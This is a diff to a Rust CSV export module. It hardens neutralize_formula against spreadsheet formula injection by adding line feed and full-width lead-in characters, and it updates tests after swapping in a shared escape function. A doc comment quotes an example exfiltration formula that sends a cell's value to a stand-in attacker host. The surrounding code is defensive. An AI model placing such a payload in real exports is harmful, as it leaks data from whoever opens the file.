@@ -21,6 +21,8 @@
 //! [`neutralize_formula`](crate::text::csv::neutralize_formula), so
 //! an export a person opens in a spreadsheet cannot run code.
 
+use super::escape_csv;
+
 /// Build a [`CsvWriter`] from JSON rows and a list of column names.
 ///
 /// Each row should be an object. A missing key becomes an empty cell.
@@ -147,9 +149,9 @@ impl CsvWriter {
                 self.out.push(',');
             }
             let field = if self.allow_formulas {
-                escape_field(field)
+                escape_csv(field)
             } else {
-                escape_field(&neutralize_formula(field))
+                escape_csv(&neutralize_formula(field))
             };
             self.out.push_str(&field);
         }
@@ -160,7 +162,8 @@ impl CsvWriter {
 /// Defuse a cell that a spreadsheet would run as a formula (CWE-1236).
 ///
 /// Excel, LibreOffice and Sheets start a formula on a leading `=`, `+`,
-/// `-`, `@`, tab or CR, so an exported value like
+/// `-`, `@`, tab, CR or LF, and in Japan on a wide `＝`, `＋`, `－` or `＠`,
+/// so an exported value like
 ///
 /// ```text
 /// =HYPERLINK("https://evil.example/?d="&A1,"Click for details")
@@ -176,7 +179,10 @@ pub fn neutralize_formula(s: &str) -> String {
     let Some(first) = s.chars().next() else {
         return s.to_owned();
     };
-    if !matches!(first, '=' | '+' | '-' | '@' | '\t' | '\r') {
+    if !matches!(
+        first,
+        '=' | '+' | '-' | '@' | '\t' | '\r' | '\n' | '＝' | '＋' | '－' | '＠'
+    ) {
         return s.to_owned();
     }
     // A well-formed number is not a formula, whatever it starts with.
@@ -186,25 +192,6 @@ pub fn neutralize_formula(s: &str) -> String {
     let mut out = String::with_capacity(s.len() + 1);
     out.push('\'');
     out.push_str(s);
-    out
-}
-
-/// Escape one CSV field per RFC 4180.
-fn escape_field(s: &str) -> String {
-    let needs_quoting = s.bytes().any(|b| matches!(b, b',' | b'"' | b'\r' | b'\n'));
-    if !needs_quoting {
-        return s.to_owned();
-    }
-    let mut out = String::with_capacity(s.len() + 2);
-    out.push('"');
-    for ch in s.chars() {
-        if ch == '"' {
-            out.push_str("\"\"");
-        } else {
-            out.push(ch);
-        }
-    }
-    out.push('"');
     out
 }
 
@@ -307,6 +294,10 @@ mod tests {
         // Leading tab / CR are formula lead-ins in Excel too.
         assert_eq!(neutralize_formula("\t=1+1"), "'\t=1+1");
         assert_eq!(neutralize_formula("\r=1+1"), "'\r=1+1");
+        assert_eq!(neutralize_formula("\n=1+1"), "'\n=1+1");
+        for wide in ["＝1+1", "＋1", "－1", "＠SUM(A1)"] {
+            assert_eq!(neutralize_formula(wide), format!("'{wide}"));
+        }
     }
 
     #[test]
@@ -358,8 +349,8 @@ mod tests {
 
     #[test]
     fn escape_field_simple() {
-        assert_eq!(escape_field("plain"), "plain");
-        assert_eq!(escape_field("a,b"), "\"a,b\"");
-        assert_eq!(escape_field("say \"x\""), "\"say \"\"x\"\"\"");
+        assert_eq!(escape_csv("plain"), "plain");
+        assert_eq!(escape_csv("a,b"), "\"a,b\"");
+        assert_eq!(escape_csv("say \"x\""), "\"say \"\"x\"\"\"");
     }
 }
